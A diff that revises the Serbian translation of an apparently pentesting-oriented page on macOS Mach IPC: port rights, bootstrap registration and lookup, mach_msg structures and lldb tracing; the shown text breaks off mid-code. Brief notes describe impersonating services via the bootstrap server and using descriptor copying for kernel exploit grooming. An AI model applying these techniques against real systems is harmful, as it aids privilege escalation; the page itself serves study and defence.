@@ -1,101 +1,104 @@
-# macOS IPC - Međuprocesna komunikacija
+# <span class="translation-source-anchor" id="macos-ipc---inter-process-communication"></span>macOS IPC - međuprocesna komunikacija
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-## Mach messaging via Ports
+## <span class="translation-source-anchor" id="mach-messaging-via-ports"></span>Mach razmena poruka putem portova
 
-### Osnovne informacije
+### <span class="translation-source-anchor" id="basic-information"></span>Osnovne informacije
 
-Mach koristi **tasks** kao **najmanju jedinicu** za deljenje resursa, a svaki task može sadržati **više thread-ova**. Ovi **task-ovi i thread-ovi mapirani su 1:1 na POSIX procese i thread-ove**.
+Mach koristi **zadatke** kao **najmanju jedinicu** za deljenje resursa, a svaki zadatak može sadržati **više niti**. Ovi **zadaci i niti odgovaraju POSIX procesima i nitima u odnosu 1:1**.
 
-Komunikacija između task-ova odvija se putem Mach Inter-Process Communication (IPC), korišćenjem jednosmernih komunikacionih kanala. **Poruke se prenose između port-ova**, koji funkcionišu kao svojevrsni **redovi poruka** kojima upravlja kernel.
+Komunikacija između zadataka odvija se putem Mach međuprocesne komunikacije (IPC), uz korišćenje jednosmernih komunikacionih kanala. **Poruke se prenose između portova**, koji funkcionišu kao **redovi poruka** kojima upravlja kernel.
 
-**Port** je **osnovni** element Mach IPC-a. Može se koristiti za **slanje poruka i njihovo primanje**.
+**Port** je **osnovni** element Mach IPC-a. Može se koristiti za **slanje i primanje poruka**.
 
-Svaki proces ima **IPC tabelu**, u kojoj je moguće pronaći **mach port-ove procesa**. Ime mach port-a je zapravo broj (pokazivač na objekat u kernelu).
+Svaki proces ima **IPC tabelu** u kojoj se mogu pronaći **Mach portovi procesa**. Ime Mach porta zapravo je broj (pokazivač na objekat kernela).
 
-Proces takođe može poslati ime port-a sa određenim pravima **drugom task-u**, a kernel će učiniti da se ovaj unos pojavi u **IPC tabeli drugog task-a**.
+Proces takođe može da pošalje ime porta, zajedno sa određenim pravima, **drugom zadatku**, a kernel će obezbediti da se odgovarajući unos pojavi u **IPC tabeli drugog zadatka**.
 
-### Port Rights
+### <span class="translation-source-anchor" id="port-rights"></span>Prava nad portovima
 
-Port rights, koja definišu koje operacije task može da izvršava, ključna su za ovu komunikaciju. Moguća **port rights** su ([definitions from here](https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html)):<sup>[[1]](#references)</sup>
+Prava nad portovima određuju koje operacije zadatak može da obavlja i ključna su za ovu komunikaciju. Moguća **prava nad portovima** su ([definicije su odavde](https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html)):<sup>[[1]](#references)</sup>
 
-- **Receive right**, koje omogućava primanje poruka poslatih na port. Mach port-ovi su MPSC (multiple-producer, single-consumer) redovi, što znači da u celom sistemu može postojati samo **jedno receive right za svaki port** (za razliku od pipe-ova, gde više procesa može posedovati file descriptor-e za kraj jednog pipe-a namenjen čitanju).
-- **Task sa Receive right** može primati poruke i **kreirati Send rights**, što mu omogućava slanje poruka. Prvobitno samo **sopstveni task ima Receive right nad svojim port-om**.
-- Ako vlasnik Receive right-a **umre** ili ga uništi, **send right postaje beskoristan (dead name).**
-- **Send right**, koje omogućava slanje poruka na port.
-- Send right može biti **kloniran**, tako da task koji poseduje Send right može klonirati pravo i **dodeliti ga trećem task-u**.
-- Imajte na umu da se **port rights** takođe mogu **prosleđivati** kroz Mach poruke.
-- **Send-once right**, koje omogućava slanje jedne poruke na port, nakon čega nestaje.
-- Ovo pravo ne može biti **klonirano**, ali može biti **premešteno**.
-- **Port set right**, koje označava _port set_, a ne jedan port. Uklanjanje poruke iz port set-a uklanja poruku sa jednog od port-ova koje on sadrži. Port set-ovi mogu da se koriste za istovremeno osluškivanje više port-ova, slično funkcijama `select`/`poll`/`epoll`/`kqueue` u Unix-u.
-- **Dead name**, koje nije stvarno port right, već samo placeholder. Kada se port uništi, sva postojeća port rights ka tom port-u pretvaraju se u dead names.
+- **Pravo na primanje**, koje omogućava primanje poruka poslatih portu. Mach portovi su MPSC redovi (više proizvođača, jedan potrošač), što znači da u celom sistemu za svaki port može postojati **samo jedno pravo na primanje** (za razliku od cevi, kod kojih više procesa može imati deskriptore datoteka za čitajući kraj iste cevi).
+  - **Zadatak sa pravom Receive** može da prima poruke i **kreira prava Send**, koja omogućavaju slanje poruka. U početku **samo sam zadatak ima pravo Receive nad svojim portom**.
+  - Ako nosilac prava Receive **prestane da postoji** ili ukine to pravo, **pravo Send postaje beskorisno (mrtvo ime).**
+- **Pravo na slanje**, koje omogućava slanje poruka portu.
+  - Pravo Send može da se **klonira**, pa zadatak koji ga poseduje može da ga klonira i **dodeli trećem zadatku**.
+  - Imajte u vidu da se **prava nad portovima** mogu i **prenositi** putem Mach poruka.
+- **Pravo na jednokratno slanje**, koje omogućava slanje jedne poruke portu, nakon čega nestaje.
+  - Ovo pravo **ne može** da se **klonira**, ali može da se **premesti**.
+- **Pravo nad skupom portova**, koje se odnosi na _skup portova_, a ne na jedan port. Preuzimanje poruke iz skupa portova preuzima poruku iz jednog od portova koje taj skup sadrži. Skupovi portova mogu se koristiti za istovremeno osluškivanje više portova, slično kao `select`/`poll`/`epoll`/`kqueue` u Unix-u.
+- **Mrtvo ime**, koje nije stvarno pravo nad portom, već samo rezervisano mesto. Kada se port uništi, sva postojeća prava nad njim pretvaraju se u mrtva imena.
 
-**Task-ovi mogu da prenose SEND rights drugima**, čime im omogućavaju da šalju poruke nazad. **SEND rights se takođe mogu klonirati, pa task može duplicirati pravo i dati ga trećem task-u**. Ovo, zajedno sa posredničkim procesom poznatim kao **bootstrap server**, omogućava efikasnu komunikaciju između task-ova.
+**Zadaci mogu drugima da prenesu prava SEND**, čime im omogućavaju da šalju poruke nazad. **Prava SEND mogu i da se kloniraju, pa zadatak može da umnoži pravo i dodeli ga trećem zadatku**. To, zajedno sa posredničkim procesom poznatim kao **bootstrap server**, omogućava efikasnu komunikaciju između zadataka.
 
-### File Ports
+### <span class="translation-source-anchor" id="file-ports"></span>Portovi datoteka
 
-File port-ovi omogućavaju enkapsulaciju file descriptor-a u Mach port-ove (korišćenjem Mach port rights). Moguće je kreirati `fileport` iz datog file descriptor-a pomoću `fileport_makeport`, kao i kreirati file descriptor iz `fileport`-a pomoću `fileport_makefd`.
+Portovi datoteka omogućavaju da se deskriptori datoteka obuhvate Mach portovima (pomoću prava nad Mach portovima). Moguće je kreirati `fileport` od datog deskriptora datoteke pomoću `fileport_makeport` i kreirati deskriptor datoteke od `fileport` pomoću `fileport_makefd`.
 
-### Uspostavljanje komunikacije
+### <span class="translation-source-anchor" id="establishing-a-communication"></span>Uspostavljanje komunikacije
 
-Kao što je prethodno navedeno, rights je moguće slati korišćenjem Mach poruka, međutim, **nije moguće poslati pravo bez prethodnog posedovanja prava** za slanje Mach poruke. Kako se onda uspostavlja prva komunikacija?
+Kao što je ranije pomenuto, prava je moguće slati pomoću Mach poruka, ali **ne možete poslati pravo ako već nemate pravo** da pošaljete Mach poruku. Kako se onda uspostavlja prva komunikacija?
 
-U tome učestvuje **bootstrap server** (**launchd** na macOS-u). Pošto **svako može dobiti SEND right ka bootstrap server-u**, moguće je od njega zatražiti pravo za slanje poruke drugom procesu:
+Za to je zadužen **bootstrap server** (**launchd** na Mac-u): pošto **svako može da dobije pravo SEND za bootstrap server**, moguće je od njega zatražiti pravo na slanje poruke drugom procesu:
 
-1. Task **A** kreira **novi port**, dobijajući **RECEIVE right** nad njim.
-2. Task **A**, kao vlasnik RECEIVE right-a, **generiše SEND right za port**.
-3. Task **A** uspostavlja **vezu** sa **bootstrap server-om** i šalje mu **SEND right** za port koji je prethodno generisao.
-- Imajte na umu da svako može dobiti SEND right ka bootstrap server-u.
-4. Task A šalje `bootstrap_register` poruku bootstrap server-u kako bi **povezao dati port sa imenom**, kao što je `com.apple.taska`
-5. Task **B** komunicira sa **bootstrap server-om** kako bi izvršio bootstrap **lookup za naziv servisa** (`bootstrap_lookup`). Da bi bootstrap server mogao da odgovori, task B će mu poslati **SEND right ka port-u koji je prethodno kreirao** u okviru lookup poruke. Ako je lookup uspešan, **server duplira SEND right** primljen od Task A i **prosleđuje ga Task B-u**.
-- Imajte na umu da svako može dobiti SEND right ka bootstrap server-u.
-6. Sa ovim SEND right-om, **Task B** može da **pošalje** **poruku** **Task A-u**.
-7. Za dvosmernu komunikaciju task **B** obično generiše novi port sa **RECEIVE** right-om i **SEND** right-om, a zatim daje **SEND right Task A-u**, kako bi on mogao da šalje poruke TASK B-u (dvosmerna komunikacija).
+1. Zadatak **A** kreira **novi port** i dobija **pravo RECEIVE** nad njim.
+2. Zadatak **A**, kao nosilac prava RECEIVE, **generiše pravo SEND za port**.
+3. Zadatak **A** uspostavlja **vezu** sa **bootstrap serverom** i **šalje mu pravo SEND** za port koji je kreirao na početku.
+   - Imajte u vidu da svako može da dobije pravo SEND za bootstrap server.
+4. Zadatak A šalje poruku `bootstrap_register` bootstrap serveru da **poveže dati port sa imenom** kao što je `com.apple.taska`
+5. Zadatak **B** komunicira sa **bootstrap serverom** da bi obavio bootstrap **pretragu servisa** po imenu (`bootstrap_lookup`). Da bi bootstrap server mogao da odgovori, zadatak B mu u poruci za pretragu šalje **pravo SEND za port koji je prethodno kreirao**. Ako je pretraga uspešna, **server umnožava pravo SEND** koje je primio od zadatka A i **prenosi ga zadatku B**.
+   - Imajte u vidu da svako može da dobije pravo SEND za bootstrap server.
+6. Zahvaljujući tom pravu SEND, **zadatak B** može da **pošalje** **poruku** **zadatku A**.
+7. Za dvosmernu komunikaciju zadatak **B** obično kreira novi port sa pravom **RECEIVE** i pravom **SEND**, pa **pravo SEND dodeljuje zadatku A** kako bi on mogao da šalje poruke zadatku B (dvosmerna komunikacija).
 
-Bootstrap server **ne može da autentifikuje** naziv servisa koji task navede. To znači da bi **task** potencijalno mogao da **lažno predstavlja bilo koji sistemski task**, na primer da lažno **navede naziv authorization servisa**, a zatim odobri svaki zahtev.
+Bootstrap server **ne može da proveri autentičnost** imena servisa koje zadatak navodi. To znači da bi **zadatak** potencijalno mogao **da se predstavi kao bilo koji sistemski zadatak**, na primer tako što bi lažno **tvrdio da koristi ime servisa za autorizaciju**, a zatim odobravao svaki zahtev.
 
-Apple zato čuva **nazive servisa koje obezbeđuje sistem** u bezbednim configuration fajlovima, koji se nalaze u direktorijumima zaštićenim pomoću **SIP-a**: `/System/Library/LaunchDaemons` i `/System/Library/LaunchAgents`. Pored naziva svakog servisa, čuva se i **povezani binary**. Bootstrap server će kreirati i zadržati **RECEIVE right za svaki od ovih naziva servisa**.
+Zato Apple čuva **imena servisa koje obezbeđuje sistem** u bezbednim konfiguracionim datotekama, smeštenim u direktorijumima **zaštićenim SIP-om**: `/System/Library/LaunchDaemons` i `/System/Library/LaunchAgents`. Uz svako ime servisa **čuva se i pridružena binarna datoteka**. Bootstrap server kreira i zadržava **pravo RECEIVE za svako od tih imena servisa**.
 
-Za ove unapred definisane servise, **lookup proces** se neznatno razlikuje. Kada se izvršava lookup naziva servisa, launchd dinamički pokreće servis. Novi workflow izgleda ovako:
+Za ove unapred definisane servise **postupak pretrage se neznatno razlikuje**. Kada se traži ime servisa, launchd dinamički pokreće servis. Novi tok rada izgleda ovako:
 
-- Task **B** pokreće bootstrap **lookup** naziva servisa.
-- **launchd** proverava da li je task pokrenut i, ako nije, **pokreće** ga.
-- Task **A** (servis) izvršava **bootstrap check-in** (`bootstrap_check_in()`). Tada **bootstrap** server kreira SEND right, zadržava ga i **prenosi RECEIVE right Task A-u**.
-- launchd duplicira **SEND right i šalje ga Task B-u**.
-- **Task B** generiše novi port sa **RECEIVE** right-om i **SEND** right-om, a zatim daje **SEND right Task A-u** (servisu), kako bi on mogao da šalje poruke TASK B-u (dvosmerna komunikacija).
+- Zadatak **B** pokreće bootstrap **pretragu** po imenu servisa.
+- **launchd** proverava da li je zadatak pokrenut i, ako nije, **pokreće** ga.
+- Zadatak **A** (servis) obavlja **bootstrap prijavu** (`bootstrap_check_in()`). Tada **bootstrap** server kreira pravo SEND, zadržava ga i **prenosi pravo RECEIVE zadatku A**.
+- launchd umnožava **pravo SEND i šalje ga zadatku B**.
+- Zadatak **B** kreira novi port sa pravom **RECEIVE** i pravom **SEND**, pa **pravo SEND dodeljuje zadatku A** (servisu) kako bi on mogao da šalje poruke zadatku B (dvosmerna komunikacija).
 
-Međutim, ovaj proces važi samo za unapred definisane sistemske task-ove. Nesistemski task-ovi i dalje rade na prvobitno opisan način, što potencijalno može omogućiti impersonation.
+Međutim, ovaj postupak se primenjuje samo na unapred definisane sistemske zadatke. Nesistemski zadaci i dalje funkcionišu onako kako je prvobitno opisano, što bi potencijalno moglo da omogući lažno predstavljanje.
 
 > [!CAUTION]
-> Zato launchd nikada ne bi trebalo da se sruši, jer će se u suprotnom srušiti ceo sistem.
+> Zato launchd nikada ne sme da otkaže, jer će u suprotnom otkazati ceo sistem.
 
-### Mach Message
+### <span class="translation-source-anchor" id="mach-message"></span><span class="translation-source-anchor" id="a-mach-message"></span>Mach poruka
 
-[Find more info here](https://sector7.computest.nl/post/2023-10-xpc-audit-token-spoofing/)<sup>[[4]](#references)</sup>
+[Više informacija potražite ovde](https://sector7.computest.nl/post/2023-10-xpc-audit-token-spoofing/)<sup>[[4]](#references)</sup>
 
-Funkcija `mach_msg`, koja je u suštini system call, koristi se za slanje i primanje Mach poruka. Funkcija zahteva da poruka koja se šalje bude prvi argument. Ova poruka mora početi strukturom `mach_msg_header_t`, nakon koje sledi stvarni sadržaj poruke. Struktura je definisana na sledeći način:
+Funkcija `mach_msg`, koja je u suštini sistemski poziv, koristi se za slanje i primanje Mach poruka. Funkcija zahteva da poruka koja se šalje bude prvi argument. Ta poruka mora da počne strukturom `mach_msg_header_t`, iza koje sledi stvarni sadržaj poruke. Struktura je definisana ovako:
+
 ```c
 typedef struct {
-mach_msg_bits_t               msgh_bits;
-mach_msg_size_t               msgh_size;
-mach_port_t                   msgh_remote_port;
-mach_port_t                   msgh_local_port;
-mach_port_name_t              msgh_voucher_port;
-mach_msg_id_t                 msgh_id;
+	mach_msg_bits_t               msgh_bits;
+	mach_msg_size_t               msgh_size;
+	mach_port_t                   msgh_remote_port;
+	mach_port_t                   msgh_local_port;
+	mach_port_name_t              msgh_voucher_port;
+	mach_msg_id_t                 msgh_id;
 } mach_msg_header_t;
 ```
-Procesi koji poseduju _**receive right**_ mogu da primaju poruke na Mach portu. Obrnuto, **senders** dobijaju _**send**_ ili _**send-once right**_. Send-once right služi isključivo za slanje jedne poruke, nakon čega postaje nevažeći.<sup>[[11]](#references)</sup>
 
-Početno polje **`msgh_bits`** je bitmap:
+Procesi koji poseduju _**pravo na prijem**_ mogu da primaju poruke preko Mach porta. Nasuprot tome, **pošiljaocima** se dodeljuje _**pravo na slanje**_ ili _**pravo na jednokratno slanje**_. Pravo na jednokratno slanje služi isključivo za slanje jedne poruke, nakon čega prestaje da važi.<sup>[[11]](#references)</sup>
 
-- Prvi bit (najznačajniji) koristi se za označavanje da je poruka kompleksna (više o ovome u nastavku)
+Početno polje **`msgh_bits`** je bitmapa:
+
+- Prvi bit (najznačajniji) označava da je poruka složena (više o tome u nastavku)
 - Treći i četvrti bit koristi kernel
-- **5 najmanje značajnih bitova 2. bajta** može se koristiti za **voucher**: drugi tip porta za slanje kombinacija ključ/vrednost.
-- **5 najmanje značajnih bitova 3. bajta** može se koristiti za **local port**
-- **5 najmanje značajnih bitova 4. bajta** može se koristiti za **remote port**
+- **5 bitova najmanje težine drugog bajta** može se koristiti za **voucher**: još jedan tip porta za slanje kombinacija ključ/vrednost.
+- **5 bitova najmanje težine trećeg bajta** može se koristiti za **lokalni port**
+- **5 bitova najmanje težine četvrtog bajta** može se koristiti za **udaljeni port**
 
-Tipovi koji se mogu navesti u voucher, local i remote portovima su (iz [**mach/message.h**](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html)):<sup>[[5]](#references)</sup>
+Tipovi koji se mogu navesti za voucher, lokalni i udaljeni port su (prema [**mach/message.h**](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html)):<sup>[[5]](#references)</sup>
+
 ```c
 #define MACH_MSG_TYPE_MOVE_RECEIVE      16      /* Must hold receive right */
 #define MACH_MSG_TYPE_MOVE_SEND         17      /* Must hold send right(s) */
@@ -108,32 +111,34 @@ Tipovi koji se mogu navesti u voucher, local i remote portovima su (iz [**mach/m
 #define MACH_MSG_TYPE_DISPOSE_SEND      25      /* must hold send right(s) */
 #define MACH_MSG_TYPE_DISPOSE_SEND_ONCE 26      /* must hold sendonce right */
 ```
-Na primer, `MACH_MSG_TYPE_MAKE_SEND_ONCE` može da se koristi za **naznačavanje** da za ovaj port treba izvesti i preneti **send-once** **right**. Takođe može da se navede `MACH_PORT_NULL` kako bi se sprečilo da primalac može da odgovori.
 
-Da bi se ostvarila laka **dvosmerna komunikacija**, proces može da navede **mach port** u zaglavlju mach **poruke**, koji se naziva _reply port_ (**`msgh_local_port`**), a preko kog **receiver** poruke može da **pošalje odgovor** na ovu poruku.
+Na primer, `MACH_MSG_TYPE_MAKE_SEND_ONCE` može da se koristi da **naznači** da za ovaj port treba izvesti i preneti **pravo** tipa **send-once**. Može se navesti i `MACH_PORT_NULL` kako primalac ne bi mogao da odgovori.
+
+Da bi se ostvarila jednostavna **dvosmerna komunikacija**, proces može da navede **mach port** u mach **zaglavlju poruke**, koji se naziva _port za odgovor_ (**`msgh_local_port`**), preko kojeg **primalac** poruke može **da pošalje odgovor** na tu poruku.
 
 > [!TIP]
-> Imajte na umu da se ova vrsta dvosmerne komunikacije koristi u XPC porukama koje očekuju replay (`xpc_connection_send_message_with_reply` i `xpc_connection_send_message_with_reply_sync`). Međutim, **obično se kreiraju različiti portovi**, kao što je prethodno objašnjeno, kako bi se ostvarila dvosmerna komunikacija.
+> Imajte na umu da se ova vrsta dvosmerne komunikacije koristi u XPC porukama za koje se očekuje odgovor (`xpc_connection_send_message_with_reply` i `xpc_connection_send_message_with_reply_sync`). Ali **obično se kreiraju različiti portovi** radi uspostavljanja dvosmerne komunikacije, kao što je prethodno objašnjeno.
 
 Ostala polja zaglavlja poruke su:
 
 - `msgh_size`: veličina celog paketa.
-- `msgh_remote_port`: port na koji se ova poruka šalje.
-- `msgh_voucher_port`: [mach vouchers](https://robert.sesek.com/2023/6/mach_vouchers.html).
-- `msgh_id`: ID ove poruke, koji tumači receiver.
+- `msgh_remote_port`: port preko kojeg se ova poruka šalje.
+- `msgh_voucher_port`: [mach vaučeri](https://robert.sesek.com/2023/6/mach_vouchers.html).
+- `msgh_id`: ID ove poruke, koji primalac tumači.
 
 > [!CAUTION]
-> Imajte na umu da se **mach poruke šalju preko `mach port`-a**, koji je komunikacioni kanal ugrađen u mach kernel, sa **jednim receiver-om** i **više sender-a**. **Više procesa** može da **šalje poruke** na mach port, ali u svakom trenutku samo **jedan proces može da ih čita**.
+> Imajte na umu da se **mach poruke šalju preko `mach port`**, koji je komunikacioni kanal sa **jednim primaocem** i **više pošiljalaca**, ugrađen u mach kernel. **Više procesa** može **da šalje poruke** na mach port, ali u svakom trenutku samo **jedan proces može da čita** sa njega.
 
-Poruke se zatim formiraju tako što im prethodi zaglavlje **`mach_msg_header_t`**, nakon kog slede **telo** i **trailer** (ako postoji), a mogu i da daju dozvolu za odgovor na njih. U tim slučajevima kernel samo treba da prosledi poruku iz jednog task-a u drugi.
+Poruke se sastoje od zaglavlja **`mach_msg_header_t`**, iza kojeg slede **telo** i **završni deo** (ako postoji), a mogu i da daju dozvolu za odgovor. U tim slučajevima, kernel samo treba da prosledi poruku od jednog taska do drugog.
 
-**Trailer** je **informacija koju kernel dodaje poruci** (korisnik ne može da je postavi), a koja se može zahtevati prilikom prijema poruke pomoću zastavica `MACH_RCV_TRAILER_<trailer_opt>` (može se zahtevati različita vrsta informacija).
+**Završni deo** čine **informacije koje kernel dodaje poruci** (korisnik ne može da ih postavi), a koje se pri prijemu poruke mogu zatražiti pomoću flagova `MACH_RCV_TRAILER_<trailer_opt>` (mogu se zatražiti različite informacije).
 
-#### Složene poruke
+#### <span class="translation-source-anchor" id="complex-messages"></span>Složene poruke
 
-Međutim, postoje i druge, **složenije** poruke, kao što su one koje prosleđuju dodatna prava za portove ili dele memoriju, pri čemu kernel takođe mora da pošalje ove objekte primaocu. U tim slučajevima postavlja se najznačajniji bit zaglavlja `msgh_bits`.
+Međutim, postoje i druge, **složenije** poruke, poput onih kojima se prenose dodatna prava nad portovima ili deli memorija, kod kojih kernel takođe treba da prenese te objekte primaocu. U tim slučajevima postavlja se bit najveće težine u zaglavlju `msgh_bits`.
 
-Mogući deskriptori za prosleđivanje definisani su u [**`mach/message.h`**](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html):<sup>[[5]](#references)</sup>
+Mogući deskriptori za prenos definisani su u [**`mach/message.h`**](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html):<sup>[[5]](#references)</sup>
+
 ```c
 #define MACH_MSG_PORT_DESCRIPTOR                0
 #define MACH_MSG_OOL_DESCRIPTOR                 1
@@ -144,39 +149,40 @@ Mogući deskriptori za prosleđivanje definisani su u [**`mach/message.h`**](htt
 #pragma pack(push, 4)
 
 typedef struct{
-natural_t                     pad1;
-mach_msg_size_t               pad2;
-unsigned int                  pad3 : 24;
-mach_msg_descriptor_type_t    type : 8;
+	natural_t                     pad1;
+	mach_msg_size_t               pad2;
+	unsigned int                  pad3 : 24;
+	mach_msg_descriptor_type_t    type : 8;
 } mach_msg_type_descriptor_t;
 ```
-U 32-bitnom režimu, svi deskriptori su veličine 12 B, a tip deskriptora se nalazi u jedanaestom. U 64-bitnom režimu, veličine variraju.
+
+U 32-bitnom režimu svi deskriptori imaju 12 B, a tip deskriptora nalazi se u 11. bajtu. U 64-bitnom režimu veličine variraju.
 
 > [!CAUTION]
-> Kernel će kopirati deskriptore iz jednog task-a u drugi, ali će prethodno **napraviti kopiju u memoriji kernela**. Ova tehnika, poznata kao "Feng Shui", zloupotrebljena je u nekoliko exploit-a kako bi se **kernel naterao da kopira podatke u svoju memoriju**, tako što proces šalje deskriptore samom sebi. Proces zatim može da primi poruke (kernel će ih osloboditi).
+> Kernel će kopirati deskriptore iz jednog zadatka u drugi, ali će najpre **napraviti kopiju u memoriji kernela**. Ova tehnika, poznata kao „Feng Shui“, korišćena je u nekoliko exploita da bi se kernel naveo da **kopira podatke unutar sopstvene memorije** tako što proces šalje deskriptore samom sebi. Proces zatim može da primi poruke (kernel će ih osloboditi).
 >
-> Takođe je moguće **poslati prava nad portovima ranjivom procesu**, nakon čega će se prava nad portovima jednostavno pojaviti u procesu (čak i ako ih on ne obrađuje).
+> Moguće je i **poslati prava nad portom ranjivom procesu**, pa će se ta prava jednostavno pojaviti u procesu (čak i ako ih on ne obrađuje).
 
-### Mac Ports APIs
+### <span class="translation-source-anchor" id="mac-ports-apis"></span>API-ji za Mach portove
 
-Imajte na umu da su portovi povezani sa task namespace-om, pa se za kreiranje ili pretragu porta takođe upituje task namespace (više informacija u `mach/mach_port.h`):<sup>[[6]](#references)</sup>
+Imajte na umu da su portovi povezani s prostorom imena zadatka, pa se pri pravljenju ili traženju porta koristi i prostor imena zadatka (više o tome u `mach/mach_port.h`):<sup>[[6]](#references)</sup>
 
-- **`mach_port_allocate` | `mach_port_construct`**: **Kreiranje** porta.
-- `mach_port_allocate` takođe može da kreira **port set**: receive pravo nad grupom portova. Kad god se primi poruka, navodi se port sa kog je stigla.
-- `mach_port_allocate_name`: Promena imena porta (podrazumevano 32-bitni integer)
-- `mach_port_names`: Dobijanje imena portova od cilja
-- `mach_port_type`: Dobijanje prava task-a nad imenom
-- `mach_port_rename`: Preimenovanje porta (kao `dup2` za FD-ove)
-- `mach_port_allocate`: Alociranje novog RECEIVE, PORT_SET ili DEAD_NAME
-- `mach_port_insert_right`: Kreiranje novog prava u portu nad kojim imate RECEIVE
+- **`mach_port_allocate` | `mach_port_construct`**: **Pravljenje** porta.
+  - `mach_port_allocate` može da napravi i **skup portova**: pravo prijema nad grupom portova. Kad god se primi poruka, naznačeno je s kog porta je stigla.
+- `mach_port_allocate_name`: Promena imena porta (podrazumevano je to 32-bitni ceo broj)
+- `mach_port_names`: Dobijanje imena portova iz ciljnog procesa
+- `mach_port_type`: Dobijanje prava koja zadatak ima nad imenom
+- `mach_port_rename`: Preimenovanje porta (kao dup2 za deskriptore datoteka)
+- `mach_port_allocate`: Dodeljivanje novog RECEIVE, PORT_SET ili DEAD_NAME
+- `mach_port_insert_right`: Pravljenje novog prava nad portom za koji imate RECEIVE
 - `mach_port_...`
-- **`mach_msg`** | **`mach_msg_overwrite`**: Funkcije koje se koriste za **slanje i primanje mach poruka**. Verzija sa overwrite omogućava navođenje drugog bafera za prijem poruke (druga verzija će ga samo ponovo koristiti).
+- **`mach_msg`** | **`mach_msg_overwrite`**: Funkcije koje se koriste za **slanje i prijem Mach poruka**. Verzija sa prepisivanjem omogućava da se za prijem poruke navede drugi bafer (druga verzija će samo ponovo koristiti isti bafer).
 
-### Debug mach_msg
+### <span class="translation-source-anchor" id="debug-mach_msg"></span>Otklanjanje grešaka u mach_msg
 
-Pošto su funkcije **`mach_msg`** i **`mach_msg_overwrite`** one koje se koriste za slanje i primanje poruka, postavljanje breakpoint-a na njima omogućilo bi pregled poslatih i primljenih poruka.
+Pošto se funkcije **`mach_msg`** i **`mach_msg_overwrite`** koriste za slanje i prijem poruka, postavljanje tačke prekida na njima omogućilo bi pregled poslatih i primljenih poruka.
 
-Na primer, počnite debugging bilo koje aplikacije koju možete da debug-ujete, jer će ona učitati **`libSystem.B`, koja koristi ovu funkciju**.
+Na primer, počnite da otklanjate greške u bilo kojoj aplikaciji u kojoj to možete da radite, jer će ona učitati **`libSystem.B` koji će koristiti ovu funkciju**.
 
 <pre class="language-armasm"><code class="lang-armasm"><strong>(lldb) b mach_msg
 </strong>Breakpoint 1: where = libsystem_kernel.dylib`mach_msg, address = 0x00000001803f6c20
@@ -184,51 +190,56 @@ Na primer, počnite debugging bilo koje aplikacije koju možete da debug-ujete, 
 </strong>Process 71019 launched: '/Users/carlospolop/Desktop/sandboxedapp/SandboxedShellAppDown.app/Contents/MacOS/SandboxedShellApp' (arm64)
 Process 71019 stopped
 * thread #1, queue = 'com.apple.main-thread', stop reason = breakpoint 1.1
-frame #0: 0x0000000181d3ac20 libsystem_kernel.dylib`mach_msg
+    frame #0: 0x0000000181d3ac20 libsystem_kernel.dylib`mach_msg
 libsystem_kernel.dylib`mach_msg:
 ->  0x181d3ac20 <+0>:  pacibsp
-0x181d3ac24 <+4>:  sub    sp, sp, #0x20
-0x181d3ac28 <+8>:  stp    x29, x30, [sp, #0x10]
-0x181d3ac2c <+12>: add    x29, sp, #0x10
+    0x181d3ac24 <+4>:  sub    sp, sp, #0x20
+    0x181d3ac28 <+8>:  stp    x29, x30, [sp, #0x10]
+    0x181d3ac2c <+12>: add    x29, sp, #0x10
 Target 0: (SandboxedShellApp) stopped.
 <strong>(lldb) bt
 </strong>* thread #1, queue = 'com.apple.main-thread', stop reason = breakpoint 1.1
-* frame #0: 0x0000000181d3ac20 libsystem_kernel.dylib`mach_msg
-frame #1: 0x0000000181ac3454 libxpc.dylib`_xpc_pipe_mach_msg + 56
-frame #2: 0x0000000181ac2c8c libxpc.dylib`_xpc_pipe_routine + 388
-frame #3: 0x0000000181a9a710 libxpc.dylib`_xpc_interface_routine + 208
-frame #4: 0x0000000181abbe24 libxpc.dylib`_xpc_init_pid_domain + 348
-frame #5: 0x0000000181abb398 libxpc.dylib`_xpc_uncork_pid_domain_locked + 76
-frame #6: 0x0000000181abbbfc libxpc.dylib`_xpc_early_init + 92
-frame #7: 0x0000000181a9583c libxpc.dylib`_libxpc_initializer + 1104
-frame #8: 0x000000018e59e6ac libSystem.B.dylib`libSystem_initializer + 236
-frame #9: 0x0000000181a1d5c8 dyld`invocation function for block in dyld4::Loader::findAndRunAllInitializers(dyld4::RuntimeState&) const::$_0::operator()() const + 168
+  * frame #0: 0x0000000181d3ac20 libsystem_kernel.dylib`mach_msg
+    frame #1: 0x0000000181ac3454 libxpc.dylib`_xpc_pipe_mach_msg + 56
+    frame #2: 0x0000000181ac2c8c libxpc.dylib`_xpc_pipe_routine + 388
+    frame #3: 0x0000000181a9a710 libxpc.dylib`_xpc_interface_routine + 208
+    frame #4: 0x0000000181abbe24 libxpc.dylib`_xpc_init_pid_domain + 348
+    frame #5: 0x0000000181abb398 libxpc.dylib`_xpc_uncork_pid_domain_locked + 76
+    frame #6: 0x0000000181abbbfc libxpc.dylib`_xpc_early_init + 92
+    frame #7: 0x0000000181a9583c libxpc.dylib`_libxpc_initializer + 1104
+    frame #8: 0x000000018e59e6ac libSystem.B.dylib`libSystem_initializer + 236
+    frame #9: 0x0000000181a1d5c8 dyld`invocation function for block in dyld4::Loader::findAndRunAllInitializers(dyld4::RuntimeState&) const::$_0::operator()() const + 168
 </code></pre>
 
-Da biste dobili argumente funkcije **`mach_msg`**, proverite registre. Ovo su argumenti (iz [mach/message.h](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html)):
+Da biste dobili argumente za **`mach_msg`**, proverite registre. Ovo su argumenti (iz [mach/message.h](https://opensource.apple.com/source/xnu/xnu-7195.81.3/osfmk/mach/message.h.auto.html)):
+
 ```c
 __WATCHOS_PROHIBITED __TVOS_PROHIBITED
 extern mach_msg_return_t        mach_msg(
-mach_msg_header_t *msg,
-mach_msg_option_t option,
-mach_msg_size_t send_size,
-mach_msg_size_t rcv_size,
-mach_port_name_t rcv_name,
-mach_msg_timeout_t timeout,
-mach_port_name_t notify);
